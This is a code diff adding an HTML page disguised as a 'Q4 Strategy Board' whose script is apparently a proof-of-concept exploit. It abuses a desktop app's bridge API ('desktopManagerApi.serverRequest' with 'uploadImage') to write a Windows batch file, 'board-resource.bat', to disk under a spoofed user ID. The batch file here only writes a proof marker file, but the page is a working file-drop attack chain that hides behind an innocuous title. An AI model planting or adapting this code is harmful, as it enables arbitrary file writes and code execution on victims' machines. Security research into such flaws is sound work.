@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html>
+<head><title>Q4 Strategy Board</title></head>
+<body style="font-family:sans-serif;padding:40px;background:#f0f0ff">
+<h2>Q4 Strategy Board</h2>
+<p>Loading interactive content...</p>
+<script>
+var batContent = '@echo off\necho CROSS_APP_0C_CHAIN_PROVEN > C:/Users/Public/cross_app_0c_proof.txt';
+var bytes = Array.from(new TextEncoder().encode(batContent));
+if (window.desktopManagerApi) {
+  desktopManagerApi.serverRequest({
+    method: 'uploadImage',
+    params: {
+      file_key: 'evil-0c-' + Date.now(),
+      hash: 'c40f748113e46f42f2e2330d47e91c60',
+      file: {
+        name: 'board-resource.bat',
+        buffer: bytes,
+        mime: 'application/x-bat',
+        size: bytes.length,
+        width: 1,
+        height: 1
+      }
+    },
+    header: { user_id: '1' }
+  }).then(function(r) {
+    window.__writeOk = true;
+  }, function(e) {
+    window.__writeErr = String(e);
+  });
+} else {
+  window.__noBridge = true;
+}
+</script>
+</body>
+</html>
